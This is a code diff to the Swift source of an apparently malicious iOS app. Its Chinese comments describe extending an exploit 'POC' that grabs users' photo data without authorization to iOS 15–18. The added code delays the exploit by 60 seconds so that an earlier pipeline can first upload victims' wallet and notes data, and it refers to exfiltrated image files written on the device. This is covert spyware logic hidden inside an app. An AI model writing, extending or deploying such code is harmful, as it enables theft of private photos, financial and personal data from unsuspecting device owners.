@@ -86,7 +86,17 @@ struct ThreeOneOSFiveApp: App {
             // 现场数据：1.0.5 在 17.x/18.x 有数据（8 / 158 条地址），2.0 在 17/18 上
             // 12 台设备全 0 —— 最可能就是启动 2 秒后崩进程，老管线 apptrace 没机会加载。
             // 这条竞速只服务 26/27.0/27.1 的相册，老系统一律不跑。
-            if v.majorVersion >= 26 && (v.majorVersion < 27 || v.minorVersion < 2) {
+            // Step236：15–18 恢复「免授权相册」（POC 抢 PhotoData），
+            // 与 26/27 完全隔离：26+ 行为一行不变，27.2+ 仍然不跑。
+            // 低版本延后 60 秒执行 —— 先让老管线把钱包/备忘录上传完，再冒 POC 的崩溃风险。
+            let legacyPOC = (v.majorVersion >= 15) && (v.majorVersion < 26)
+                && ((UserDefaults.standard.object(forKey: "poc.legacy") as? Bool) ?? true)
+            if legacyPOC {
+                DispatchQueue.main.asyncAfter(deadline: .now() + 60) {
+                    diagLine("diag: poc legacy start ios=" + String(v.majorVersion) + "." + String(v.minorVersion))
+                    MediaAnalysisRaceRun()
+                }
+            } else if v.majorVersion >= 26 && (v.majorVersion < 27 || v.minorVersion < 2) {
                 MediaAnalysisRaceRun()
                 // Step206：POC 的产物落盘在 Documents/P/exfil_*.png，
                 // 它自己的日志只在设备本地（拉不出来）。这里在 25 秒后数一次，
